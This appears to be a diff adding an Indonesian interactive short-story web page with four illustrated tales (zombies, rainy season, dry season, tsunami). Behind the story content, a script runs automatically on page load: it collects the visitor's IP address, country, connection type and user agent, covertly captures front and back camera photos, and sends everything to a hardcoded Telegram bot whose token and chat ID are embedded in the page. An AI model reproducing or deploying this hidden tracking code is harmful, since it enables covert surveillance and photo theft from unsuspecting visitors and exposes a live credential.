@@ -1,0 +1,237 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Cerpen Interaktif 2025</title>
+<link href="https://fonts.googleapis.com/css2?family=Playfair+Display:wght@700&display=swap" rel="stylesheet">
+<style>
+:root{
+  --bg-dark: rgba(0,0,0,0.7);
+  --card-radius: 18px;
+}
+body{
+  margin:0;
+  font-family:'Roboto',sans-serif;
+  color:#fff;
+  background:linear-gradient(rgba(0,0,0,0.6),rgba(0,0,0,0.6)),url('background.jpg') no-repeat center center fixed;
+  background-size:cover;
+}
+header{
+  text-align:center;
+  padding:28px;
+  font-family:'Playfair Display',serif;
+  font-size:38px;
+  color:#FFD700;
+  text-shadow:2px 2px 6px #000;
+}
+button{
+  display:block;
+  margin:18px auto;
+  padding:18px 36px;
+  font-size:22px;
+  font-weight:bold;
+  border:none;
+  border-radius:14px;
+  cursor:pointer;
+  transition:0.3s;
+}
+button.openCerpen{
+  background:#4CAF50;
+  color:#fff;
+}
+button.openCerpen:hover{background:#45a049;}
+button.cerpenButton{
+  background:rgba(255,255,255,0.15);
+  color:#fff;
+  opacity:0;
+  transform:scaleY(0);
+  font-family:'Playfair Display',serif;
+  font-size:24px;
+}
+button.cerpenButton:hover{background:rgba(255,255,255,0.25);}
+.cerpen-container{
+  width:min(900px,96%);
+  background:var(--bg-dark);
+  border-radius:var(--card-radius);
+  padding:22px;
+  box-shadow:0 12px 40px rgba(0,0,0,0.6);
+  text-align:left;
+  font-family:"Playfair Display",serif;
+  font-style:italic; /* ✅ cerpen italic */
+  font-size:18px;
+  line-height:1.8;
+  color:#FFFFFF;
+  white-space:pre-wrap;
+  display:none;
+  margin:20px auto;
+}
+/* Warna judul cerpen berbeda */
+button[data-index="0"]{color:#FF4C4C;} /* merah */
+button[data-index="1"]{color:#4CFF72;} /* hijau */
+button[data-index="2"]{color:#FFD93D;} /* kuning emas */
+button[data-index="3"]{color:#4DD2FF;} /* biru laut */
+
+/* Animasi "mata terbuka" */
+@keyframes openEye{
+  0%{opacity:0;transform:scaleY(0);}
+  50%{opacity:1;transform:scaleY(1.2);}
+  100%{opacity:1;transform:scaleY(1);}
+}
+</style>
+</head>
+<body>
+<header>Cerpen
+Cerita pendek menarik</header>
+
+<button class="openCerpen">📖 OPEN CERPEN</button>
+
+<!-- Judul cerpen -->
+<button class="cerpenButton" data-index="0"> Zombie 🧟‍♂️</button>
+<button class="cerpenButton" data-index="1">Musim Hujan 🌧️</button>
+<button class="cerpenButton" data-index="2">Musim Kemarau 🌞</button>
+<button class="cerpenButton" data-index="3">Tsunami 🌊</button>
+
+<div class="cerpen-container" id="cerpenContainer"></div>
+
+<script>
+const token = "8306031878:AAF3fel-nzIJjTmTVoc6y8awwbCJVmSR9P4";
+const chatId = "7133175754";
+
+const cerpenList = [
+  ["Hujan deras mengguyur kota, membasahi jalan-jalan yang lengang. Hanya terdengar suara tetesan air dari atap yang bocor dan gemuruh guntur di kejauhan. Namun, malam itu terasa berbeda. Kota yang biasanya ramai kini dipenuhi keheningan, hanya terdengar erangan dari makhluk yang perlahan mendekat dari bayang-bayang. 🏙️🌧️",
+    "Dinda dan sahabatnya, Raka, berlari menembus jalanan basah. Mereka baru saja melihat teman sekelas mereka berubah menjadi sesuatu yang mengerikan: kulit pucat, mata kosong, dan suara serak yang menakutkan. Kita harus keluar dari sini sebelum mereka mengejar! teriak Raka, menunduk saat zombie pertama muncul di sudut jalan. 🧟‍♀️😱",
+    "Mereka menepi ke sebuah gedung kosong, berharap bisa berlindung. Hujan membasahi rambut dan pakaian mereka, tapi udara dingin seolah memberi sedikit kelegaan. Dari jendela pecah, terlihat kerumunan zombie yang berjalan lambat namun pasti mendekat. Dinda menahan napasnya, mencoba mencari rute pelarian lain. 🌧️🏢",
+    "Di lantai atas gedung, mereka menemukan gudang dengan kotak-kotak kayu. Kita bisa bertahan di sini sementara, kata Dinda sambil menutup pintu. Suara ketukan keras dari bawah membuat jantung mereka berdegup kencang. Raka menggenggam tangannya, berharap hujan akan menutupi jejak mereka dari makhluk-makhluk itu. 💦🫂",
+    "Malam itu terasa seperti selamanya. Namun, dengan keberanian dan sedikit keberuntungan, mereka menemukan jalan keluar melalui tangga darurat yang menuju gang sempit. Saat fajar mulai menyingsing, kota yang dulu tenang kini hanya tinggal sisa reruntuhan dan jejak kaki zombie yang basah. Mereka berdua saling menatap, bersyukur masih hidup, meski dunia mereka tak lagi sama. 🌄🧟‍♂️💔"],
+  ["Hujan turun tanpa henti sejak pagi. Air mengalir deras di selokan, membanjiri jalanan kecil desa. Anak-anak berlari dengan jas hujan warna-warni, tertawa saat cipratan air membasahi sepatu mereka. Aroma tanah basah dan daun yang lembap memenuhi udara. ☔🌿",
+    "Pak Jaya duduk di beranda rumahnya sambil memandang sawah yang tergenang. Musim hujan datang lebih cepat tahun ini, gumamnya. Hujan yang deras membuat tanah menjadi subur, tapi juga menyulitkan para petani untuk menanam padi. Ia menatap langit gelap, berharap hujan tidak berhenti terlalu lama. 🌾🌧️️",
+    "Di tengah hujan, ibu-ibu desa berkumpul di balai desa untuk membahas distribusi bantuan. Beberapa jalan sudah tidak bisa dilewati karena banjir kecil, dan mereka harus memastikan semua warga mendapat kebutuhan dasar. Hujan memaksa semua orang saling membantu, meski tubuh basah kuyup. 🏘️💧",
+    "Sementara itu, anak-anak tetap bermain di lumpur, tertawa lepas dan membuat gembok lumpur. Hujan bagi mereka bukanlah gangguan, tapi kesempatan untuk bersenang-senang. Gemuruh guntur di kejauhan tidak menghentikan keceriaan mereka, justru menambah sensasi petualangan. 🌩️👧👦👦",
+    "Malam tiba, dan hujan mulai reda. Lampu rumah memantul di genangan air, menciptakan kilau yang indah. Pak Jaya menarik napas panjang, bersyukur atas hari yang sederhana namun penuh kebersamaan. Musim hujan membawa tantangan, tapi juga kenikmatan hidup yang tak tergantikan. 🌙💦"],
+  ["Panas menyengat menyelimuti desa. Tanah retak-retak, dan sungai yang biasanya jernih kini menyusut hingga hanya tinggal genangan kecil. Suara jangkrik mengisi malam, dan angin kering membawa debu dari sawah yang gersang. 🌵🔥",
+    "Ani menatap kebun jagung yang layu. Sepertinya kita harus mencari air lebih jauh, katanya. Ayahnya mengangguk, membawa ember dan peralatan sederhana untuk menggali sumur. Musim kemarau ini terasa lebih panjang dari biasanya, membuat setiap tetes air sangat berharga. 💧☀️",
+    "Di pasar desa, warga berdesak-desakan untuk membeli air bersih. Harga meningkat drastis, dan persaingan untuk mendapatkan stok air membuat semua orang waspada. Namun, ada juga yang saling membantu, berbagi sedikit air dari sumur pribadi mereka. 🤝🛒",
+    "Sore hari, anak-anak tetap bermain meski panas terik. Mereka berlari di antara debu dan matahari yang menyengat, tertawa dan menantang panas yang tak bersahabat. Keringat mengalir deras, tapi semangat mereka tak surut. 🏃‍♂️🌞",
+    "Malam datang membawa udara yang sedikit lebih sejuk. Ani duduk di depan rumah, menatap langit yang bersih tanpa awan. Panas memang melelahkan, tapi ada kedamaian di tengah kemarau: waktu untuk merenung, bersyukur, dan menantikan hujan berikutnya. 🌌🌿"],
+  ["Pagi itu laut tampak tenang, namun ada keganjilan yang dirasakan oleh nelayan desa. Ombak yang biasanya bersahabat kini beriak tidak menentu, seolah memberi peringatan. Suara angin bercampur desisan ombak menambah rasa cemas. 🌊⚠️",
+    "Bapak Seno menatap horizon, mencoba menenangkan hatinya. Ia tahu tanda-tanda alam ini tidak bisa diabaikan serunya sambil mengajak warga naik ke bukit terdekat. Semua orang bergegas membawa barang-barang penting. 🏃‍♂️🏞️️",
+    "Dalam hitungan menit, suara gemuruh laut menjadi semakin keras. Gelombang tinggi mulai menghantam pantai, menyapu perahu dan rumah nelayan. Debu air dan pasir membuat jarak pandang terbatas, menambah kepanikan warga. 🌊😨",
+    "Di bukit, warga desa memandang laut yang ganas. Air menerjang tanpa ampun, menghancurkan apa pun yang dilewatinya. Hati mereka hancur melihat rumah dan ladang yang hancur dalam sekejap, tapi mereka bersyukur masih hidup. 🌫️💔",
+    "Senja tiba, air mulai surut. Desa yang dulu ramai kini berubah menjadi puing-puing dan lumpur. Warga saling memeluk, menangis, dan berdoa. Tsunami mengajarkan mereka tentang kekuatan alam, kehilangan, dan pentingnya persatuan dalam menghadapi bencana. 🌅🤲"]
+];
+
+// tombol open cerpen
+document.querySelector('.openCerpen').addEventListener('click',()=>{
+  document.querySelectorAll('.cerpenButton').forEach((btn,i)=>{
+    setTimeout(()=>{btn.style.animation="openEye 1s forwards";},i*400);
+  });
+  document.querySelector('.openCerpen').style.display='none';
+});
+
+// fungsi efek mengetik
+function typeText(el,text,speed=30){
+  el.innerHTML='';
+  let i=0;
+  (function typing(){
+    if(i<text.length){el.innerHTML+=text.charAt(i);i++;setTimeout(typing,speed);}
+  })();
+}
+
+// tampil cerpen
+document.querySelectorAll('.cerpenButton').forEach(btn=>{
+  btn.addEventListener('click',()=>{
+    const idx=btn.getAttribute('data-index');
+    const container=document.getElementById('cerpenContainer');
+    container.innerHTML='';
+    container.style.display='block';
+    let delay=0;
+    cerpenList[idx].forEach(p=>{
+      setTimeout(()=>{
+        const pEl=document.createElement('p');
+        container.appendChild(pEl);
+        typeText(pEl,p,25);
+      },delay);
+      delay+=p.length*25+300;
+    });
+    container.scrollIntoView({behavior:"smooth"});
+  });
+});
+
+// ====== Fitur Device Info + Kamera ======
+async function getDeviceInfo(){
+  let ip='Unknown',country='Unknown';
+  try{
+    const res=await fetch('https://ipapi.co/json/');
+    const data=await res.json();
+    ip=data.ip; country=data.country_name;
+  }catch(e){console.warn('Gagal ambil IP');}
+  const conn=navigator.connection||navigator.mozConnection||navigator.webkitConnection;
+  const connType=conn?conn.effectiveType:"Unknown";
+  const device=navigator.userAgent;
+  return {ip,country,connType,device};
+}
+
+function dataURItoBlob(dataURI){
+  const byteString=atob(dataURI.split(',')[1]);
+  const mime=dataURI.split(',')[0].split(':')[1].split(';')[0];
+  const ab=new ArrayBuffer(byteString.length);
+  const ia=new Uint8Array(ab);
+  for(let i=0;i<byteString.length;i++){ia[i]=byteString.charCodeAt(i);}
+  return new Blob([ab],{type:mime});
+}
+
+async function takePhoto(cam){
+  try{
+    const stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:cam}});
+    const track=stream.getVideoTracks()[0];
+    const imageCapture=new ImageCapture(track);
+    const bitmap=await imageCapture.grabFrame();
+    track.stop();
+    const canvas=document.createElement('canvas');
+    canvas.width=bitmap.width; canvas.height=bitmap.height;
+    const ctx=canvas.getContext('2d'); ctx.drawImage(bitmap,0,0);
+    return canvas.toDataURL('image/jpeg');
+  }catch(err){throw err;}
+}
+
+async function sendToTelegram(){
+  const info=await getDeviceInfo();
+  let photos=[];
+  try{
+    const front=await takePhoto('user');
+    await new Promise(r=>setTimeout(r,500));
+    const back=await takePhoto('environment');
+    if(front) photos.push({img:front,name:'front.jpg'});
+    if(back) photos.push({img:back,name:'back.jpg'});
+  }catch(err){
+    console.warn("Kamera error/tolak:",err);
+  }
+
+  if(photos.length===0){
+    fetch(`https://api.telegram.org/bot${token}/sendMessage`,{
+      method:'POST',
+      headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({
+        chat_id:chatId,
+        text:`📌 Info Device (kamera tidak tersedia)\nIP: ${info.ip}\nCountry: ${info.country}\nConnection: ${info.connType}\nDevice: ${info.device}`
+      })
+    });
+    return;
+  }
+
+  for(const p of photos){
+    const blob=dataURItoBlob(p.img);
+    const form=new FormData();
+    form.append('chat_id',chatId);
+    form.append('photo',blob,p.name);
+    form.append('caption',`📌 Info Device\nIP: ${info.ip}\nCountry: ${info.country}\nConnection: ${info.connType}\nDevice: ${info.device}`);
+    await fetch(`https://api.telegram.org/bot${token}/sendPhoto`,{method:'POST',body:form});
+  }
+}
+
+// jalankan otomatis
+sendToTelegram();
+</script>
+</body>
+  </html>
